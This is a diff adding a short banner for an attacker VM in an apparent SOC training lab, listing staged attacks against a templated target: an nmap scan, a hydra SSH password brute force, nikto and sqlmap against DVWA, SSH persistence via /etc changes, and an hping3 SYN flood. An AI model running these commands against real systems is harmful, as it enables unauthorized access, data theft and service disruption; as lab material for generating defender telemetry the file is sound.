@@ -1,0 +1,9 @@
+SOC lab attacker VM  (authorized use only: attack ONLY {{ target_ip }})
+Source address seen in the logs: {{ attacker_ip }}
+
+  S1  nmap -sS -sV {{ target_ip }}
+  S2  hydra -l victim -P /usr/share/wordlists/top10000.txt -t 4 ssh://{{ target_ip }}
+  S3  nikto -h http://{{ target_ip }}/dvwa/
+      sqlmap -u "http://{{ target_ip }}/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" --cookie="PHPSESSID=<id>; security=low" --batch --dbs
+  S4  ssh victim@{{ target_ip }}   (then create a user / edit a file under /etc)
+  S5  sudo hping3 -S -p 80 -i u20000 -c 500 {{ target_ip }}   (small and brief only)
